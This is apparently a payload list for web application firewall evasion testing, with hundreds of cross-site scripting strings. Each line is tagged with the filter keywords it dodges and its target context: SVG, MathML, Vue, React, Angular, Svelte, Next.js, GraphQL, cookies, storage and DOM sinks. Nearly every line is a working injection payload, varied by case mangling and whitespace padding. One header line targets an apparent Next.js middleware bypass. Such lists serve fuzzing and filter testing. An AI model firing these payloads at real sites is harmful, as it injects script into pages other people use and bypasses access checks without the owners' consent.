+[WAF:onerror|FIELD:svg|CONTEXT:svg|ENCODING:utf8]><svg><animate onbegin=alert(1) attributeName=x dur=1s>
+[WAF:onerror|FIELD:svg|CONTEXT:svg|ENCODING:utf8]><svg><aNiMate OnbEGIn=aLert(1) AtTRiButEnaMe=x duR=1s>
+[WAF:onerror|FIELD:svg|CONTEXT:svg|ENCODING:utf8]> <svg>  <animate onbegin = alert ( 1 )  attributeName = x dur = 1s> 
+[WAF:onerror|FIELD:svg|CONTEXT:svg|ENCODING:utf8]><sVg><animate onbegin=alERT(1) attributeName=x dur=1s>
+[WAF:onerror|FIELD:svg|CONTEXT:svg|ENCODING:utf8]><svG><anImATe onbEgin=ALeRT(1) atTribuTeName=x dUr=1S>
+[WAF:onerror|FIELD:svg|CONTEXT:svg|ENCODING:utf8]><svg><animate onbegin=AlERT(1) attributeName=x dur=1s>
+[WAF:onerror|FIELD:svg|CONTEXT:svg|ENCODING:utf8]><SVG><animate onbegin=alert(1) attributeName=x dur=1s>
+[WAF:onerror|FIELD:svg|CONTEXT:svg|ENCODING:utf8]><svg><set onbegin=alert(1) attributeName=x to=y>
+[WAF:onerror|FIELD:svg|CONTEXT:svg|ENCODING:utf8]><svg><sEt onBEgin=AlErt(1) attRibUteName=x to=y>
+[WAF:onerror|FIELD:svg|CONTEXT:svg|ENCODING:utf8]><svg><set onbegin=AlERT(1) attributeName=x to=y>
+[WAF:onerror|FIELD:svg|CONTEXT:svg|ENCODING:utf8]><Svg><set onbegin=alert(1) attributeName=x to=y>
+[WAF:onerror|FIELD:svg|CONTEXT:svg|ENCODING:utf8]><sVG><set onbegin=AleRT(1) attributeName=x to=y>
+[WAF:onerror|FIELD:svg|CONTEXT:svg|ENCODING:utf8]><svG><SeT onBeGin=ALErT(1) aTTrIbutEnAmE=X to=Y>
+[WAF:onerror|FIELD:svg|CONTEXT:svg|ENCODING:utf8]>	<svg>		<set	onbegin	=	alert	(	1	)		attributeName	=	x	to	=	y>	
+[WAF:|FIELD:mathml|CONTEXT:html|ENCODING:utf8]><math><maction actiontype="statusline#http://example.com" xlink:href="javascript:alert(1)">CLICK</maction></math>
+[WAF:|FIELD:mathml|CONTEXT:html|ENCODING:utf8]><math><maction actiontype="statusline#http://example.com" xlink:href="jAVAscRiPT:aLErT(1)">CLICK</maction></math>
+[WAF:|FIELD:mathml|CONTEXT:html|ENCODING:utf8]><math><maction actiontype="statusline#http://example.com" xlink:href="jAvAscRipt:aleRt(1)">CLICK</maction></math>
+[WAF:|FIELD:mathml|CONTEXT:html|ENCODING:utf8]><math><maction actiontype=`statusline#http://example.com` xlink:href=`javascript:alert(1)`>CLICK</maction></math>
+[WAF:|FIELD:mathml|CONTEXT:html|ENCODING:utf8]><maTH><mactIoN actioNtype="Statusline#hTTP://examplE.cOm" Xlink:HREf="jAVascRiPt:ALeRT(1)">CLICk</mactioN></matH>
+[WAF:|FIELD:mathml|CONTEXT:html|ENCODING:utf8]><math><MActiOn actIontYpe="staTUslinE#htTp://exaMplE.cOM" XLiNK:href="JavasCriPt:aleRt(1)">CLICK</mActION></math>
+[WAF:|FIELD:mathml|CONTEXT:html|ENCODING:utf8]> <math>  <maction actiontype = "statusline#http : //example.com" xlink : href = "javascript : alert ( 1 ) "> CLICK </maction>  </math> 
+[WAF:script,alert|FIELD:vue|CONTEXT:js|ENCODING:utf8]{{constructor.constructor('alert(1)')()}}
+[WAF:script,alert|FIELD:vue|CONTEXT:js|ENCODING:utf8] {  { constructor.constructor ( 'alert ( 1 ) ' )  (  )  }  } 
+[WAF:script,alert|FIELD:vue|CONTEXT:js|ENCODING:utf8]{{constructor.constructor('ALERt(1)')()}}
+[WAF:script,alert|FIELD:vue|CONTEXT:js|ENCODING:utf8]{{constructor.constructor('aLeRt(1)')()}}
+[WAF:script,alert|FIELD:vue|CONTEXT:js|ENCODING:utf8]{{conSTructor.conStructOr('AleRT(1)')()}}
+[WAF:script,alert|FIELD:vue|CONTEXT:js|ENCODING:utf8]{{coNstructOr.consTructOr('alert(1)')()}}
+[WAF:script,alert|FIELD:vue|CONTEXT:js|ENCODING:utf8]{{_c.constructor('alert(1)')()}}
+[WAF:script,alert|FIELD:vue|CONTEXT:js|ENCODING:utf8] {  { _c.constructor ( 'alert ( 1 ) ' )  (  )  }  } 
+[WAF:script,alert|FIELD:vue|CONTEXT:js|ENCODING:utf8]{{_c.ConstrUcTor('AlERT(1)')()}}
+[WAF:script,alert|FIELD:vue|CONTEXT:js|ENCODING:utf8]{{_C.COnstructoR('alert(1)')()}}
+[WAF:script,alert|FIELD:vue|CONTEXT:js|ENCODING:utf8]{{_c.constructor('aLERt(1)')()}}
+[WAF:script,alert|FIELD:vue|CONTEXT:js|ENCODING:utf8]{{_c.constructor('ALErT(1)')()}}
+[WAF:script,alert|FIELD:vue|CONTEXT:html_attr|ENCODING:utf8]"><img src=x onerror=alert(1)>
+[WAF:script,alert|FIELD:vue|CONTEXT:html_attr|ENCODING:utf8]"><Img Src=X oNerROR=AleRT(1)>
+[WAF:script,alert|FIELD:vue|CONTEXT:html_attr|ENCODING:utf8]"><IMG src=x ONeRROr=aleRT(1)>
+[WAF:script,alert|FIELD:vue|CONTEXT:html_attr|ENCODING:utf8]'><img src=x onerror=alert(1)>
+[WAF:script,alert|FIELD:vue|CONTEXT:html_attr|ENCODING:utf8]"><img src=x onERRor=alERT(1)>
+[WAF:script,alert|FIELD:vue|CONTEXT:html_attr|ENCODING:utf8]">	<img	src	=	x	onerror	=	alert	(	1	)	>	
+[WAF:script,alert|FIELD:vue|CONTEXT:html_attr|ENCODING:utf8]"><img SRC=x oneRRoR=aleRt(1)>
+[WAF:script,alert|FIELD:vue|CONTEXT:html_attr|ENCODING:utf8]"><img src=x oNerROR=alert(1)>
+[WAF:script,onerror|FIELD:vue|CONTEXT:html_attr|ENCODING:utf8]" v-html="<img src=x onerror=alert(1)>"
+[WAF:script,onerror|FIELD:vue|CONTEXT:html_attr|ENCODING:utf8]" v-html="<img src=x OnerrOr=alert(1)>"
+[WAF:script,onerror|FIELD:vue|CONTEXT:html_attr|ENCODING:utf8]" v-HTml="<img srC=x ONERrOR=ALErT(1)>"
+[WAF:script,onerror|FIELD:vue|CONTEXT:html_attr|ENCODING:utf8]" v-HtmL="<iMg src=x onerrOR=alErt(1)>"
+[WAF:script,onerror|FIELD:vue|CONTEXT:html_attr|ENCODING:utf8]" v-html = " <img src = x onerror = alert ( 1 ) > "
+[WAF:script,onerror|FIELD:vue|CONTEXT:html_attr|ENCODING:utf8]' v-html='<img src=x onerror=alert(1)>'
+[WAF:script,onerror|FIELD:vue|CONTEXT:html_attr|ENCODING:utf8]" v-html="<Img src=x onerror=alert(1)>"
+[WAF:script,onerror|FIELD:vue|CONTEXT:html_attr|ENCODING:utf8]" v-html="<img src=x OnerROR=aLeRt(1)>"
+[WAF:script,onerror|FIELD:vue|CONTEXT:html_attr|ENCODING:utf8]" v-html="<img src=x ONERRoR=alERt(1)>"
+[WAF:alert,onerror|FIELD:react|CONTEXT:html_attr|ENCODING:utf8]" dangerouslySetInnerHTML={{__html: '<img src=x onerror=prompt(1)>'}} x="
+[WAF:alert,onerror|FIELD:react|CONTEXT:html_attr|ENCODING:utf8]" dangerouslySetInnerHTML={{__html: '<ImG src=x oNerrOr=pROMpt(1)>'}} x="
+[WAF:alert,onerror|FIELD:react|CONTEXT:html_attr|ENCODING:utf8]" dangerouslySetInnerHTML={{__html: '<img src=x OnERROr=prompt(1)>'}} x="
+[WAF:alert,onerror|FIELD:react|CONTEXT:html_attr|ENCODING:utf8]" dangerouslySetInnerHTML={{__html: `<img src=x onerror=prompt(1)>`}} x="
+[WAF:alert,onerror|FIELD:react|CONTEXT:html_attr|ENCODING:utf8]" dangerouslySetInnerHTML={{__html: '<ImG src=x onerror=prompt(1)>'}} x="
+[WAF:alert,onerror|FIELD:react|CONTEXT:html_attr|ENCODING:utf8]" DangerouslySeTInNerHTMl={{__HtmL: '<Img srC=x onERrOR=Prompt(1)>'}} x="
+[WAF:alert,onerror|FIELD:react|CONTEXT:html_attr|ENCODING:utf8]" danGerouslysEtInnErHTML={{__hTMl: '<img src=x onerroR=PrOMpT(1)>'}} x="
+[WAF:alert,onerror|FIELD:react|CONTEXT:html_attr|ENCODING:utf8]" dangerouslySetInnerHTML={{__html: '<img src=x oNerrOr=pROmpT(1)>'}} x="
+[WAF:alert,onerror|FIELD:react|CONTEXT:html_attr|ENCODING:utf8]" dangerouslySetInnerHTML =  {  { __html :  ' <img src = x onerror = prompt ( 1 ) > ' }  }  x = "
+[WAF:alert,onerror|FIELD:react|CONTEXT:js|ENCODING:utf8]'; confirm(1); //
+[WAF:alert,onerror|FIELD:react|CONTEXT:js|ENCODING:utf8]'; COnfIRM(1); //
+[WAF:alert,onerror|FIELD:react|CONTEXT:js|ENCODING:utf8]'; cONfirm(1); //
+[WAF:alert,onerror|FIELD:react|CONTEXT:js|ENCODING:utf8]' ;  confirm ( 1 )  ;  //
+[WAF:alert,onerror|FIELD:react|CONTEXT:js|ENCODING:utf8]'; CoNfIrM(1); //
+[WAF:script|FIELD:angular|CONTEXT:html|ENCODING:utf8]>{{'a'.constructor.prototype.charAt=[].join;$eval('x=alert(1)');}}
+[WAF:script|FIELD:angular|CONTEXT:html|ENCODING:utf8]>{{'a'.conStruCTor.prOtotypE.cHarat=[].join;$EvAl('X=alERT(1)');}}
+[WAF:script|FIELD:angular|CONTEXT:html|ENCODING:utf8]>{{'a'.constructor.prototype.charAt=[].join;$EVaL('x=aLeRT(1)');}}
+[WAF:script|FIELD:angular|CONTEXT:html|ENCODING:utf8]>{{'a'.consTruCtor.proToType.chaRaT=[].join;$EVaL('X=ALeRt(1)');}}
+[WAF:script|FIELD:angular|CONTEXT:html|ENCODING:utf8]> {  { 'a'.constructor.prototype.charAt = [].join ; $eval ( 'x = alert ( 1 ) ' )  ;  }  } 
+[WAF:script|FIELD:angular|CONTEXT:html|ENCODING:utf8]>{{'a'.constructor.prototype.charAt=[].join;$evaL('x=aLERt(1)');}}
+[WAF:script|FIELD:angular|CONTEXT:html_attr|ENCODING:utf8]" ng-bind-html="<img src=x onerror=alert(1)>"
+[WAF:script|FIELD:angular|CONTEXT:html_attr|ENCODING:utf8]" ng-bind-html="<img src=x onerrOr=alert(1)>"
+[WAF:script|FIELD:angular|CONTEXT:html_attr|ENCODING:utf8]" ng-bind-html="<img src=x oneRrOr=alErt(1)>"
+[WAF:script|FIELD:angular|CONTEXT:html_attr|ENCODING:utf8]" ng-bind-html="<iMG src=x onerror=alert(1)>"
+[WAF:script|FIELD:angular|CONTEXT:html_attr|ENCODING:utf8]" ng-bind-html = " <img src = x onerror = alert ( 1 ) > "
+[WAF:script|FIELD:angular|CONTEXT:html_attr|ENCODING:utf8]" nG-biND-HtmL="<img SRc=X oneRROr=AleRt(1)>"
+[WAF:script|FIELD:angular|CONTEXT:html_attr|ENCODING:utf8]" Ng-binD-HtMl="<img src=x OneRrOR=alert(1)>"
+[WAF:script|FIELD:angular|CONTEXT:html_attr|ENCODING:utf8]" ng-bind-html="<iMG src=x oNeRror=aLeRt(1)>"
+[WAF:alert|FIELD:svelte|CONTEXT:html|ENCODING:utf8]>{@html "<img src=x onerror=prompt(1)>"}
+[WAF:alert|FIELD:svelte|CONTEXT:html|ENCODING:utf8]>{@html `<img src=x onerror=prompt(1)>`}
+[WAF:alert|FIELD:svelte|CONTEXT:html|ENCODING:utf8]> { @html " <img src = x onerror = prompt ( 1 ) > " } 
+[WAF:alert|FIELD:svelte|CONTEXT:html|ENCODING:utf8]>{@html "<iMg src=x ONeRrOR=prOmpT(1)>"}
+[WAF:alert|FIELD:svelte|CONTEXT:html|ENCODING:utf8]>{@html "<img src=x OnERRor=prompt(1)>"}
+[WAF:alert|FIELD:svelte|CONTEXT:html|ENCODING:utf8]>{@htmL "<Img Src=x onerROr=promPt(1)>"}
+[WAF:alert|FIELD:svelte|CONTEXT:html|ENCODING:utf8]>{@hTmL "<ImG Src=x OneRRoR=prompT(1)>"}
+[WAF:alert|FIELD:svelte|CONTEXT:html|ENCODING:utf8]>{@html "<img src=x ONError=proMpT(1)>"}
+[WAF:alert|FIELD:svelte|CONTEXT:html|ENCODING:utf8]>{@html "<iMG src=x onerror=prompt(1)>"}
+[WAF:alert|FIELD:svelte|CONTEXT:html_attr|ENCODING:utf8]" on:click={alert(1)} foo="
+[WAF:alert|FIELD:svelte|CONTEXT:html_attr|ENCODING:utf8]" on:click={aLERt(1)} foo="
+[WAF:alert|FIELD:svelte|CONTEXT:html_attr|ENCODING:utf8]" on:click={ALeRt(1)} foo="
+[WAF:alert|FIELD:svelte|CONTEXT:html_attr|ENCODING:utf8]" on:CLick={aleRt(1)} Foo="
+[WAF:alert|FIELD:svelte|CONTEXT:html_attr|ENCODING:utf8]"	on	:	click	=		{	alert	(	1	)		}		foo	=	"
+[WAF:alert|FIELD:svelte|CONTEXT:html_attr|ENCODING:utf8]" on:click={alerT(1)} foo="
+[WAF:alert|FIELD:svelte|CONTEXT:html_attr|ENCODING:utf8]' on:click={alert(1)} foo='
+[WAF:onerror|FIELD:nextjs|CONTEXT:url|ENCODING:utf8]/_next/image?url=https://example.com&w=1&q=1"><script>alert(1)</script>
+[WAF:onerror|FIELD:nextjs|CONTEXT:url|ENCODING:utf8]/_next/image?url=https://example.com&w=1&q=1"><SCRiPt>aLerT(1)</SCRiPt>
+[WAF:onerror|FIELD:nextjs|CONTEXT:url|ENCODING:utf8]/_next/image?url=https://example.com&w=1&q=1"><sCripT>AlErt(1)</sCripT>
+[WAF:onerror|FIELD:nextjs|CONTEXT:url|ENCODING:utf8]/_Next/ImAGe?urL=httPs://EXAmpLE.Com&w=1&q=1"><scRiPT>ALert(1)</scRiPT>
+[WAF:onerror|FIELD:nextjs|CONTEXT:url|ENCODING:utf8]/_next/image?url=https://example.com&w=1&q=1"><scRiPT>alert(1)</scRiPT>
+[WAF:onerror|FIELD:nextjs|CONTEXT:url|ENCODING:utf8]/_next/image?url = https : //example.com&w = 1&q = 1"> <script> alert ( 1 )  </script> 
+[WAF:onerror|FIELD:nextjs|CONTEXT:url|ENCODING:utf8]/_neXt/image?uRL=httPs://exaMPle.cOm&w=1&q=1"><ScRipt>alerT(1)</sCRipt>
+[WAF:onerror|FIELD:nextjs|CONTEXT:http|ENCODING:utf8]x-middleware-subrequest: middleware
+[WAF:onerror|FIELD:nextjs|CONTEXT:http|ENCODING:utf8]x-middLEware-subrEquest: miDDLeWAre
+[WAF:onerror|FIELD:nextjs|CONTEXT:http|ENCODING:utf8]x-middleware-subrequest	:		middleware
+[WAF:onerror|FIELD:nextjs|CONTEXT:http|ENCODING:utf8]x-middleWAre-suBrequest: Middleware
+[WAF:|FIELD:graphql|CONTEXT:json|ENCODING:utf8]", "query": "query { __typename }", "variables": {"id": "<img src=x onerror=alert(1)>"}
+[WAF:|FIELD:graphql|CONTEXT:json|ENCODING:utf8]", "query": "query { __typename }", "variables": {"id": "<img src=x ONErROr=alert(1)>"}
+[WAF:|FIELD:graphql|CONTEXT:json|ENCODING:utf8]", "query": "query { __typename }", "variables": {"id": "<img src=x oNerrOR=alerT(1)>"}
+[WAF:|FIELD:graphql|CONTEXT:json|ENCODING:utf8]", "queRy": "querY { __typEnAmE }", "variabLes": {"Id": "<iMg src=x oneRrOr=alert(1)>"}
+[WAF:|FIELD:graphql|CONTEXT:json|ENCODING:utf8]`, `query`: `query { __typename }`, `variables`: {`id`: `<img src=x onerror=alert(1)>"}
+[WAF:|FIELD:graphql|CONTEXT:json|ENCODING:utf8]", "query": "query { __typename }", "variables": {"id": "<Img src=x OnerroR=alErT(1)>"}
+[WAF:|FIELD:graphql|CONTEXT:json|ENCODING:utf8]", "query": "query { __typename }", "variables": {"id": "<Img src=x onerror=alert(1)>"}
+[WAF:|FIELD:graphql|CONTEXT:json|ENCODING:utf8]", "query" :  "query  {  __typename  } ", "variables" :   { "id" :  " <img src = x onerror = alert ( 1 ) > " } 
+[WAF:|FIELD:graphql|CONTEXT:json|ENCODING:utf8]", "qUeRy": "qUerY { __typeName }", "vaRiabLEs": {"Id": "<ImG src=x oNeRRor=aLeRt(1)>"}
+[WAF:script,alert|FIELD:webrtc|CONTEXT:js|ENCODING:utf8]'; pc.createDataChannel('x', {id: 1, priority: 'high'}).onopen = function(){alert(1)}; //
+[WAF:script,alert|FIELD:webrtc|CONTEXT:js|ENCODING:utf8]'	;		pc.createDataChannel	(	'x',		{	id	:		1,	priority	:		'high'	}		)	.onopen		=		function	(		)		{	alert	(	1	)		}		;		//
+[WAF:script,alert|FIELD:webrtc|CONTEXT:js|ENCODING:utf8]'; pc.createDataChannel('x', {id: 1, priority: 'high'}).onopen = fUNCtiON(){aLert(1)}; //
+[WAF:script,alert|FIELD:webrtc|CONTEXT:js|ENCODING:utf8]'; Pc.crEatedatAChanneL('x', {id: 1, PrIoriTy: 'hIGh'}).oNopen = funCtion(){alErt(1)}; //
+[WAF:script,alert|FIELD:webrtc|CONTEXT:js|ENCODING:utf8]'; pc.creAteDATaChanneL('x', {id: 1, PrioRitY: 'High'}).onopen = FuNCTiON(){alerT(1)}; //
+[WAF:script,alert|FIELD:webrtc|CONTEXT:js|ENCODING:utf8]'; pc.createDataChannel('x', {id: 1, priority: 'high'}).onopen = fuNctION(){aLERT(1)}; //
+[WAF:script,alert|FIELD:websocket|CONTEXT:url|ENCODING:utf8]ws://example.com/"><script>alert(1)</script>
+[WAF:script,alert|FIELD:websocket|CONTEXT:url|ENCODING:utf8]ws://ExamPlE.COM/"><Script>alerT(1)</scripT>
+[WAF:script,alert|FIELD:websocket|CONTEXT:url|ENCODING:utf8]ws://example.com/'><script>alert(1)</script>
+[WAF:script,alert|FIELD:websocket|CONTEXT:url|ENCODING:utf8]ws://example.com/"><SCRiPT>alERT(1)</SCRiPT>
+[WAF:script,alert|FIELD:websocket|CONTEXT:url|ENCODING:utf8]ws://example.com/"><ScRIpT>aleRt(1)</ScRIpT>
+[WAF:script,alert|FIELD:websocket|CONTEXT:url|ENCODING:utf8]wS://eXampLe.com/"><scrIpT>alErt(1)</scrIpT>
+[WAF:script,alert|FIELD:websocket|CONTEXT:url|ENCODING:utf8]ws : //example.com/"> <script> alert ( 1 )  </script> 
+[WAF:script,alert|FIELD:websocket|CONTEXT:url|ENCODING:utf8]ws://example.com/"><scriPT>alert(1)</scriPT>
+[WAF:script,onerror|FIELD:postmessage|CONTEXT:js|ENCODING:utf8]'; window.addEventListener('message', function(e){eval(e.data)}); //
+[WAF:script,onerror|FIELD:postmessage|CONTEXT:js|ENCODING:utf8]'; wIndoW.addEveNtListENer('MessAge', funcTion(E){EVAL(e.daTa)}); //
+[WAF:script,onerror|FIELD:postmessage|CONTEXT:js|ENCODING:utf8]'; wInDow.addEventListener('message', FUNCTION(e){EvAl(e.data)}); //
+[WAF:script,onerror|FIELD:postmessage|CONTEXT:js|ENCODING:utf8]'; wINdOW.addEventListener('message', FUnction(e){EVal(e.data)}); //
+[WAF:script,onerror|FIELD:postmessage|CONTEXT:js|ENCODING:utf8]' ;  window.addEventListener ( 'message', function ( e )  { eval ( e.data )  }  )  ;  //
+[WAF:script,onerror|FIELD:postmessage|CONTEXT:js|ENCODING:utf8]'; WINdOW.addeveNtlIstEner('mESsAGe', FUnCtioN(E){evAL(e.data)}); //
+[WAF:alert,onerror|FIELD:localstorage|CONTEXT:js|ENCODING:utf8]'; localStorage.setItem('x', '<img src=x onerror=prompt(1)>'); //
+[WAF:alert,onerror|FIELD:localstorage|CONTEXT:js|ENCODING:utf8]' ;  localStorage.setItem ( 'x', ' <img src = x onerror = prompt ( 1 ) > ' )  ;  //
+[WAF:alert,onerror|FIELD:localstorage|CONTEXT:js|ENCODING:utf8]`; localStorage.setItem(`x`, `<img src=x onerror=prompt(1)>'); //
+[WAF:alert,onerror|FIELD:localstorage|CONTEXT:js|ENCODING:utf8]'; localStorage.setItem('x', '<img src=x ONeRrOR=PRoMPt(1)>'); //
+[WAF:alert,onerror|FIELD:localstorage|CONTEXT:js|ENCODING:utf8]'; localStorage.setItem('x', '<imG src=x onerROr=prOMpT(1)>'); //
+[WAF:alert,onerror|FIELD:localstorage|CONTEXT:js|ENCODING:utf8]'; localStorage.setItem('x', '<IMg src=x onerror=prompt(1)>'); //
+[WAF:alert,onerror|FIELD:localstorage|CONTEXT:js|ENCODING:utf8]'; lOCaLSToRage.setITem('X', '<img src=x onErRoR=pROmpt(1)>'); //
+[WAF:alert,onerror|FIELD:localstorage|CONTEXT:js|ENCODING:utf8]'; localsToRage.sEtitEm('x', '<iMg Src=X onerrOr=PRomPt(1)>'); //
+[WAF:alert,onerror|FIELD:localstorage|CONTEXT:js|ENCODING:utf8]'; localStorage.setItem('x', '<img src=x OneRror=prompt(1)>'); //
+[WAF:script|FIELD:sessionstorage|CONTEXT:js|ENCODING:utf8]'; sessionStorage.setItem('x', '<svg onload=alert(1)>'); //
+[WAF:script|FIELD:sessionstorage|CONTEXT:js|ENCODING:utf8]'; SeSsIonStorage.SetITEM('x', '<SVg onlOAd=ALERt(1)>'); //
+[WAF:script|FIELD:sessionstorage|CONTEXT:js|ENCODING:utf8]'; sessionSTOrage.seTItEm('X', '<SVG OnLoAD=aleRt(1)>'); //
+[WAF:script|FIELD:sessionstorage|CONTEXT:js|ENCODING:utf8]'; sessionStorage.setItem('x', '<svg ONLOAd=ALerT(1)>'); //
+[WAF:script|FIELD:sessionstorage|CONTEXT:js|ENCODING:utf8]'; sessionStorage.setItem('x', '<svG onLOAd=alERT(1)>'); //
+[WAF:script|FIELD:sessionstorage|CONTEXT:js|ENCODING:utf8]'; sessionStorage.setItem('x', '<svG onload=alert(1)>'); //
+[WAF:script|FIELD:sessionstorage|CONTEXT:js|ENCODING:utf8]`; sessionStorage.setItem(`x`, `<svg onload=alert(1)>'); //
+[WAF:script|FIELD:sessionstorage|CONTEXT:js|ENCODING:utf8]'; sessionStorage.setItem('x', '<svg onLOAD=alert(1)>'); //
+[WAF:script|FIELD:sessionstorage|CONTEXT:js|ENCODING:utf8]' ;  sessionStorage.setItem ( 'x', ' <svg onload = alert ( 1 ) > ' )  ;  //
+[WAF:alert|FIELD:cookie|CONTEXT:http|ENCODING:utf8]Cookie: session=alert(1)//
+[WAF:alert|FIELD:cookie|CONTEXT:http|ENCODING:utf8]Cookie: session=aLERt(1)//
+[WAF:alert|FIELD:cookie|CONTEXT:http|ENCODING:utf8]COokIe: SESsIoN=aLert(1)//
+[WAF:alert|FIELD:cookie|CONTEXT:http|ENCODING:utf8]CooKie: Session=alERt(1)//
+[WAF:alert|FIELD:cookie|CONTEXT:http|ENCODING:utf8]Cookie: session=aLert(1)//
+[WAF:alert|FIELD:cookie|CONTEXT:http|ENCODING:utf8]Cookie
+:
+
+session
+=
+alert
+(
+1
+)
+//
+[WAF:onerror|FIELD:cookie|CONTEXT:js|ENCODING:utf8]'; document.cookie = "x=<img src=x onerror=alert(1)>"; //
+[WAF:onerror|FIELD:cookie|CONTEXT:js|ENCODING:utf8]'; document.cookie = "x=<iMg src=x onerror=alert(1)>"; //
+[WAF:onerror|FIELD:cookie|CONTEXT:js|ENCODING:utf8]' ;  document.cookie  =  "x =  <img src = x onerror = alert ( 1 ) > " ;  //
+[WAF:onerror|FIELD:cookie|CONTEXT:js|ENCODING:utf8]`; document.cookie = `x=<img src=x onerror=alert(1)>'; //
+[WAF:onerror|FIELD:cookie|CONTEXT:js|ENCODING:utf8]'; dOcUmEnT.cookie = "x=<iMG src=x OneRror=AlERt(1)>"; //
+[WAF:onerror|FIELD:cookie|CONTEXT:js|ENCODING:utf8]'; dOcUMeNt.coOkiE = "x=<Img sRc=x onerrOr=alerT(1)>"; //
+[WAF:onerror|FIELD:cookie|CONTEXT:js|ENCODING:utf8]'; doCumenT.cookie = "x=<img src=x OneRrOr=aLERT(1)>"; //
+[WAF:onerror|FIELD:cookie|CONTEXT:js|ENCODING:utf8]'; document.cookie = "x=<img src=x oNerrOR=alert(1)>"; //
+[WAF:onerror|FIELD:cookie|CONTEXT:js|ENCODING:utf8]'; documENT.CooKie = "x=<imG src=x ONERRor=aLeRt(1)>"; //
+[WAF:|FIELD:domxss|CONTEXT:url|ENCODING:utf8]#<img src=x onerror=alert(1)>
+[WAF:|FIELD:domxss|CONTEXT:url|ENCODING:utf8]#<img src=x oneRROr=ALerT(1)>
+[WAF:|FIELD:domxss|CONTEXT:url|ENCODING:utf8]#<imG src=x ONERrOr=alERt(1)>
+[WAF:|FIELD:domxss|CONTEXT:url|ENCODING:utf8]#<iMg sRc=X oNeRRor=alert(1)>
+[WAF:|FIELD:domxss|CONTEXT:url|ENCODING:utf8]#
+<img
+src
+=
+x
+onerror
+=
+alert
+(
+1
+)
+>
+
+[WAF:|FIELD:domxss|CONTEXT:url|ENCODING:utf8]#<img SrC=X onerRor=alert(1)>
+[WAF:|FIELD:domxss|CONTEXT:url|ENCODING:utf8]#<img src=x ONErrOr=alert(1)>
+[WAF:|FIELD:domxss|CONTEXT:url|ENCODING:utf8]#<iMG src=x onerror=alert(1)>
+[WAF:|FIELD:domxss|CONTEXT:js|ENCODING:utf8]'; location.hash = "#<img src=x onerror=alert(1)>"; //
+[WAF:|FIELD:domxss|CONTEXT:js|ENCODING:utf8]' ;  location.hash  =  "# <img src = x onerror = alert ( 1 ) > " ;  //
+[WAF:|FIELD:domxss|CONTEXT:js|ENCODING:utf8]'; location.hash = "#<img src=x ONERrOR=alert(1)>"; //
+[WAF:|FIELD:domxss|CONTEXT:js|ENCODING:utf8]'; lOCatIoN.hash = "#<img src=X oNerrOr=alErt(1)>"; //
+[WAF:|FIELD:domxss|CONTEXT:js|ENCODING:utf8]'; location.hash = "#<img src=x onERrOr=alert(1)>"; //
+[WAF:|FIELD:domxss|CONTEXT:js|ENCODING:utf8]`; location.hash = `#<img src=x onerror=alert(1)>'; //
+[WAF:|FIELD:domxss|CONTEXT:js|ENCODING:utf8]'; location.hash = "#<iMG Src=x oneRRor=aleRT(1)>"; //
+[WAF:|FIELD:domxss|CONTEXT:js|ENCODING:utf8]'; location.hash = "#<IMg src=x onErROr=aLERT(1)>"; //
+[WAF:script,alert,onerror|FIELD:domxss|CONTEXT:js|ENCODING:utf8]'; location = 'javascript:alert(1)'; //
+[WAF:script,alert,onerror|FIELD:domxss|CONTEXT:js|ENCODING:utf8]'; location = 'JAVasCRIPT:aLErT(1)'; //
+[WAF:script,alert,onerror|FIELD:domxss|CONTEXT:js|ENCODING:utf8]'
+;
+
+location
+
+=
+
+'javascript
+:
+alert
+(
+1
+)
+'
+;
+
+//
+[WAF:script,alert,onerror|FIELD:domxss|CONTEXT:js|ENCODING:utf8]'; lOcAtiOn = 'JAvascRIPt:aLeRt(1)'; //
+[WAF:script,alert,onerror|FIELD:domxss|CONTEXT:js|ENCODING:utf8]'; locAtiON = 'javasCript:AlERT(1)'; //
+[WAF:script,alert,onerror|FIELD:domxss|CONTEXT:js|ENCODING:utf8]'; location = 'javascrIpt:ALErT(1)'; //
+[WAF:(),script,alert|FIELD:eval|CONTEXT:js|ENCODING:utf8]'; eval('prompt(1)'); //
+[WAF:(),script,alert|FIELD:eval|CONTEXT:js|ENCODING:utf8]'; Eval('pROmPt(1)'); //
+[WAF:(),script,alert|FIELD:eval|CONTEXT:js|ENCODING:utf8]'; EvaL('PRomPt(1)'); //
+[WAF:(),script,alert|FIELD:eval|CONTEXT:js|ENCODING:utf8]' ;  eval ( 'prompt ( 1 ) ' )  ;  //
+[WAF:(),script,alert|FIELD:eval|CONTEXT:js|ENCODING:utf8]'; eVAL('prOmpt(1)'); //
+[WAF:(),script,alert|FIELD:eval|CONTEXT:js|ENCODING:utf8]'; EVAl('PRompT(1)'); //
+[WAF:(),script,alert|FIELD:eval|CONTEXT:js|ENCODING:utf8]'; Function('alert(1)')(); //
+[WAF:(),script,alert|FIELD:eval|CONTEXT:js|ENCODING:utf8]'; FuNcTIon('AleRt(1)')(); //
+[WAF:(),script,alert|FIELD:eval|CONTEXT:js|ENCODING:utf8]' ;  Function ( 'alert ( 1 ) ' )  (  )  ;  //
+[WAF:(),script,alert|FIELD:eval|CONTEXT:js|ENCODING:utf8]'; funCTIOn('AlERt(1)')(); //
+[WAF:(),script,alert|FIELD:eval|CONTEXT:js|ENCODING:utf8]'; FUnctION('ALERT(1)')(); //
+[WAF:(),script,alert|FIELD:eval|CONTEXT:js|ENCODING:utf8]'; FuncTION('AleRt(1)')(); //
+[WAF:(),script,alert|FIELD:eval|CONTEXT:js|ENCODING:utf8]`; Function(`alert(1)')(); //
+[WAF:(),script,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]'; setTimeout('alert(1)', 0); //
+[WAF:(),script,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]'; SetTimEout('Alert(1)', 0); //
+[WAF:(),script,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]'; setTimeout('ALErt(1)', 0); //
+[WAF:(),script,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]'; setTimeout('alERT(1)', 0); //
+[WAF:(),script,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]' ;  setTimeout ( 'alert ( 1 ) ', 0 )  ;  //
+[WAF:(),script,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]'; seTtIMEout('alert(1)', 0); //
+[WAF:(),script,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]'; setInterval('confirm(1)', 0); //
+[WAF:(),script,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]'; SetInTeRvAL('COnFIRm(1)', 0); //
+[WAF:(),script,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]'; sEtInTErval('CONFirm(1)', 0); //
